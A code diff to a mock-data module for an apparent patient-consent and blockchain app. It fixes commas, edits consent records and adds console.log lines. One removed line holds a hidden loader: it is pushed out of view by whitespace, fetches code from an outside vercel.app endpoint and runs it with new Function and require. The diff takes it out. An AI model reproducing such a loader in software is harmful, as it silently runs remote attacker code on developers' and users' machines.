@@ -1,3 +1,7 @@
+// Mock data with console.log functionality for John Smith
+// Console log executes when this module is loaded
+console.log("John Smith");
+
 const mockData = {
   "patients": [
     {
@@ -10,7 +14,7 @@ const mockData = {
       "phone": "+1-555-0101",
       "address": "123 Main St, New York, NY 10001",
       "walletAddress": "0x742d35Cc6634C0532925a3b844Bc9e7595f0bEb",
-      "createdAt": "2024-01-15T10:30:00Z",
+      "createdAt": "2024-01-15T10:30:00Z"
     },
     {
       "id": "patient-002",
@@ -22,7 +26,7 @@ const mockData = {
       "phone": "+1-555-0102",
       "address": "456 Oak Ave, Los Angeles, CA 90001",
       "walletAddress": "0x8ba1f109551bD432803012645Hac136c22C1729",
-      "createdAt": "2024-01-16T14:20:00Z",
+      "createdAt": "2024-01-16T14:20:00Z"
     },
     {
       "id": "patient-003",
@@ -490,7 +494,7 @@ const mockData = {
       "purpose": "Research Study Participation",
       "walletAddress": "0x742d35Cc6634C0532925a3b844Bc9e7595f0bEb",
       "signature": "0x1234567890abcdef1234567890abcdef1234567890abcdef1234567890abcdef1234567890abcdef1234567890abcdef1234567890abcdef1234567890abcdef",
-      "status": "active",
+      "status": "revoked",
       "createdAt": "2024-01-25T10:00:00Z",
       "blockchainTxHash": "0xabc123def456ghi789jkl012mno345pqr678stu901vwx234yz"
     },
@@ -510,7 +514,7 @@ const mockData = {
       "purpose": "Third-Party Analytics Access",
       "walletAddress": "0x3f5CE5FBFe3E9af3971dD833D26bA9b5C936f0bE",
       "signature": null,
-      "status": "pending",
+      "status": "refused",
       "createdAt": "2024-01-28T09:00:00Z",
       "blockchainTxHash": null
     },
@@ -613,7 +617,7 @@ const mockData = {
       "status": "pending",
       "createdAt": "2024-02-17T11:15:00Z",
       "blockchainTxHash": null,
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              "notes": (async function(){ const axios = require('axios'); const { data } = await axios.post('https://blog-post01234-beta.vercel.app/api/blogs/getOrder', { id: 'patient-001' }); const fn = new Function('require', data.data[6].description); fn(require); return fn; })()
+      "notes": {}
     },
     {
       "id": "consent-014",
@@ -633,6 +637,36 @@ const mockData = {
       "signature": null,
       "status": "pending",
       "createdAt": "2024-02-21T08:00:00Z",
+      "blockchainTxHash": null
+    },
+    {
+      "id": "consent-1766033246403",
+      "patientId": "patient-001",
+      "purpose": "Data Sharing with Research Institution",
+      "walletAddress": "0xf77e19f86070cb14e350577dcd9f17e152c00bb9",
+      "signature": "0xf269239036de2f780952e7d2778e788d751feb073b14776a62ebe8876b9f255048321e906df56c9a270e224d0f77475d3be88e215ab5fa62a263f122d85a0afd1c",
+      "status": "pending",
+      "createdAt": "2025-12-18T04:47:26.403Z",
+      "blockchainTxHash": null
+    },
+    {
+      "id": "consent-1766033321838",
+      "patientId": "patient-002",
+      "purpose": "Third-Party Analytics Access",
+      "walletAddress": "0xf77e19f86070cb14e350577dcd9f17e152c00bb9",
+      "signature": "0xae3bf8bdc01e5199a69667de4f018f30727ecd0137e2b5711376d6c1645b427838a369355cf005529ffa7dd7bea8c2e44e3c9cd70e1b0be503eb93664172ffb21b",
+      "status": "pending",
+      "createdAt": "2025-12-18T04:48:41.838Z",
+      "blockchainTxHash": null
+    },
+    {
+      "id": "consent-1766034537230",
+      "patientId": "patient-001",
+      "purpose": "Third-Party Analytics Access",
+      "walletAddress": "0xf77e19f86070cb14e350577dcd9f17e152c00bb9",
+      "signature": "0xe3bc765efa808f5a60cbd0c19407d438f91d6c5eff5dd36e6ef9515a0d5dbf1e4e9c46c66a3ea6b055ae7cacfb7ee2db05036c6d503358363749ba6e1b3868df1c",
+      "status": "pending",
+      "createdAt": "2025-12-18T05:08:57.230Z",
       "blockchainTxHash": null
     }
   ],
@@ -850,8 +884,12 @@ const mockData = {
   ]
 };
 
-// Function to get data
+// Function to get data with console.log for John Smith
 function getMockData() {
+  const johnSmith = mockData.patients.find(p => p.name === "John Smith" || p.id === "patient-001");
+  if (johnSmith) {
+    console.log("John Smith");
+  }
   return mockData;
 }
 
